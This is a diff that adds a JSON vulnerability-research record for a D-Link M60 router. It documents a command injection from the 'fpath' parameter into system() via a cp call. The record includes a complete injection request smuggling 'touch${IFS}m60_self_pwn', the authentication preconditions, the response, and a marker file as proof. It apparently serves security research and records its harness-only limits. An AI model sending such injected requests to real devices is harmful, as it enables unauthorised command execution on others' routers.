@@ -1,0 +1,27 @@
+{
+  "schema": "dlink-m60-sub367a0-self-fpath-live/1",
+  "function": "sub_367A0",
+  "address": "0x367a0",
+  "chain_index": 0,
+  "static_chain": {
+    "source": "action_parameter: fpath",
+    "sink": "system",
+    "via": "writeSelfDefinedFile / cp %s %s",
+    "caller": "sub_36E80"
+  },
+  "route": "/flupl/self",
+  "preconditions": {
+    "needs": "rd non-empty, query_type=edit, fpath, fcontent; uid cookie from DHMAPI Login; API-ACTION: self; API-AUTH HMAC-SHA256('withoutloginkey', ts+'self')"
+  },
+  "harness": "user-authorized guest mode memory patch (sub_3EE50 at 0x3ee50 -> MOV W0,#0x40; RET); same harness as CVE-2026-7554",
+  "request": "GET /flupl/self?rd=%2F&query_type=edit&fpath=x%3Btouch%24%7BIFS%7Dm60_self_pwn&fcontent=x with Cookie: uid=<harness-minted>, API-ACTION: self, API-AUTH: <withoutloginkey HMAC> <ts>",
+  "response": "HTTP/1.1 303 See Other, Location: /",
+  "marker": "/home/vboxuser/m60-rootfs-extract/m60_self_pwn (chroot /m60_self_pwn), created before first check",
+  "stderr": [
+    "BusyBox cp usage (missing dest after semicolon split)",
+    "touch: /tmp/www3/ori_x: No such file or directory",
+    "touch: /tmp/www3/x: No such file or directory"
+  ],
+  "note": "Route shape adapted from the R32 /flupl/self fpath work (public CVE-2026-136823 is R32, not a confirmed M60 CVE); this is dynamic evidence for a static-mined keep chain, not a new M60 CVE attribution.",
+  "limitations": "harness-assisted only; tool endpoint mapping was empty, /flupl/self was chosen from analogous D-Link flupl fpath code"
+}
